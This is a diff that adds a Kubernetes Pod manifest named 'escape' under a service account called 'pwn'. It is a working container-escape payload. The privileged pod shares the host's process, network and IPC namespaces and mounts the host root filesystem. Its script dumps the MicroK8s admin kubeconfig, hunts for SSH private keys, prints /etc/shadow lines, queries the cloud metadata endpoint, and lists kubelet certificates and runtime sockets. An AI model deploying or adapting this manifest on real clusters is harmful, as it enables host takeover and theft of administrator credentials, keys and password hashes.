@@ -1,0 +1,53 @@
+apiVersion: v1
+kind: Pod
+metadata:
+  name: escape
+spec:
+  hostPID: true
+  hostNetwork: true
+  hostIPC: true
+  serviceAccountName: pwn
+  restartPolicy: Never
+  containers:
+  - name: escape
+    image: curlimages/curl:8.1.2
+    securityContext:
+      privileged: true
+    volumeMounts:
+    - name: hostroot
+      mountPath: /host
+      readOnly: true
+    command: ["/bin/sh","-c"]
+    args:
+    - |
+      echo "=====ESCAPE-START====="
+      hostname; id; uname -a
+      echo "=== OS-RELEASE ==="
+      head -6 /host/etc/os-release 2>/dev/null
+      echo "=== HOST-ROOT-LS ==="
+      ls /host/ 2>/dev/null
+      echo "=== MICROK8S-CREDS ==="
+      ls -la /host/var/snap/microk8s/current/credentials/ 2>/dev/null
+      echo "=== CLIENT.CONFIG (admin kubeconfig) ==="
+      cat /host/var/snap/microk8s/current/credentials/client.config 2>/dev/null | head -40
+      echo "=== SSH-KEYS ==="
+      ls -la /host/root/.ssh/ 2>/dev/null
+      find /host/root /host/home /host/home/* -maxdepth 3 \( -name 'id_rsa' -o -name 'id_ed25519' -o -name '*.pem' -o -name 'authorized_keys' \) 2>/dev/null | head -40
+      echo "=== SHADOW-PROOF ==="
+      head -3 /host/etc/shadow 2>/dev/null
+      echo "=== IMDS ==="
+      timeout 3 curl -s http://169.254.169.254/latest/meta-data/ 2>/dev/null | head -20
+      echo "IMDS-DONE"
+      echo "=== CLOUD-INIT ==="
+      ls /host/var/lib/cloud/instance/ 2>/dev/null
+      echo "=== RUNTIME-SOCKETS ==="
+      ls -la /host/var/run/ 2>/dev/null | grep -iE 'docker|containerd|crio|kubelet'
+      echo "=== KUBELET-PKI ==="
+      ls -la /host/var/lib/kubelet/pki/ 2>/dev/null | head
+      echo "=====ESCAPE-END====="
+      sleep 60
+  volumes:
+  - name: hostroot
+    hostPath:
+      path: /
+      type: Directory
